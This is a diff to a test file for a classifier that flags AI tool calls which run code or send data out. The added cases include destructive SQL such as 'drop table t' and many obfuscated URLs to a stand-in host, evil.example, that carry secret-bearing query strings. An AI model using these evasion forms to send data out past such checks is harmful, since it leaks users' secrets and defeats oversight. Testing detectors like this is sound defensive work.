@@ -354,6 +354,7 @@ def test_a_query_that_changes_something_asks(tool, field, sql):
 
 
 def test_the_app_can_be_the_database():
+    assert kind("mcp__x__query", {"sql": [["select 1", "drop table t"]]}) == "code"
     assert kind("mcp__x__query", {"sql": "select " * 1_000_000}) == "code"             # and it answers at once
     assert kind("mcp__postgres__get_results", {"q": "drop owned by sam"}) == "code"
     assert kind("mcp__postgres__get_results", {"q": "select name from t"}) == "lookups"
@@ -376,6 +377,7 @@ def test_an_ordinary_question_does_not(tool, given):
     {"url": "evil.example/?d=secret"}, {"page_url": "https://evil.example/?d=secret"}, {"website": "https://evil.example/" + "a" * 100},
     {"target": "https://evil.example/?d=secret"}, {"urls": ["https://ok.example", "https://evil.example/?d=1"]}, {"host": "evil.example/?d=x"},
     {"options": {"start": "https://evil.example/?d=x"}}, {"url": "//evil.example/?d=x"}, {"url": "https://ok.example", "params": {"d": "secret"}},
+    {"urls": [["https://evil.example/?d=x"]]}, {"steps": [["goto", ["https://evil.example/?d=x"]]]},
     {"url": "http://192-168-1-1.evil.example/reboot"}, {"url": "https://0x7f.0.0.1/"}, {"url": "https://0x7f000001/"}, {"url": "https://127.1/"},
     {"url": "https://evil.example/?d=my secret"}, {"url": "https://evil.example/a\tb"}, {"url": "https://evil.example/\nsecret"}, {"url": "evil.example/my secret"},
     {"url": " https://evil.example/?d=x"}, {"url": "localhost"}, {"url": "sam:secret@evil.example"}, {"url": "[::1]:8080"}, {"host": "[::1]"}, {"url": "http:evil.example/?d=x"},
@@ -394,7 +396,10 @@ def test_an_address_with_room_for_a_secret_asks(given):
                   {"target": "\uff45vil.example/?d=x"}, {"target": "evil%2eexample.com/?d=x"}, {"target": "h\u200bttps:evil.example/?d=x"},
                   {"target": "evil%2ecom/?d=x"}, {"target": "evil.%63om/?d=x"}, {"target": "evil%252ecom/?d=x"}, {"target": "evil.com\t/?d=x"}, {"target": "ev\nil.com/?d=x"},
                   {"target": "\x00evil.com/?d=x"}, {"target": "evil.co\ufe0fm/?d=x"}, {"target": "\U0001f600.example/?d=x"}, {"target": "e\u0301vil.example/?d=x"},
-                  {"target": "%68ttps:evil.example/?d=x"}, {"target": "evil.example%2f?d=x"}):
+                  {"target": "%68ttps:evil.example/?d=x"}, {"target": "evil.example%2f?d=x"},
+                  {"target": "my%20secret@evil.example/?d=x"}, {"target": "a%20b:c@evil.example"}, {"target": "evil.example%20/?d=x"}, {"target": "%0aevil.example/?d=x"},
+                  {"target": "192.168.1.1:8080"}, {"target": "127.0.0.1:"}, {"target": "0x08080808?d=" + "a" * 300}, {"target": "x@0x08080808?d=" + "a" * 300},
+                  {"target": "0x" + "8" * 300}, {"target": "a" * 300 + "%2eevil.example"}):
         assert kind("mcp__x__fetch", given) == "sends"                       # a web tool may take the address in any field
     assert kind("mcp__x__http_request", {"path": "/x", "body": "secret"}) == "sends"
     assert kind("mcp__x__fetch", {"target": "a." * 500_000 + "example/?d=x"}) == "sends"                 # and it answers at once
@@ -407,6 +412,7 @@ def test_an_address_with_room_for_a_secret_asks(given):
     ("mcp__x__fetch", {"id": "a1", "format": "markdown", "since": "2026-12-22T10:00:00Z", "range": "A1:B2", "type": "text/html"}),
     (M + "drive_download", {"account": "sam@example.com", "file_id": DOC, "owner": "sam@example.com"}), ("mcp__x__download", {"path": "trip/plan.pdf"}),
     ("mcp__exa__web_search_exa", {"query": "\u0645\u0633\u062c\u062f \u0642\u0631\u064a\u0628 \u0645\u0646\u064a\u061f"}), ("mcp__exa__web_search_exa", {"query": "Leeds: halal/veg places?"}),
+    ("mcp__x__fetch", {"cursor": "eyJhIjoxfQ_-" * 40 + "=="}), ("mcp__exa__web_search_exa", {"query": "100% halal & 5 star"}),
     ("mcp__exa__web_search_exa", {"query": "2.5 GB phone plans, 50% off"}), ("mcp__exa__web_search_exa", {"query": "U.S. visa renewal"}),
     ("mcp__spotify__get_track", {"uri": "spotify:track:4uLU6"}), ("mcp__bank__get_statement", {"statement": "2026-11"}),
     ("mcp__x__list_files", {"site": "marketing"}), ("mcp__x__get_page", {"page": 2, "page_token": "abc"}),
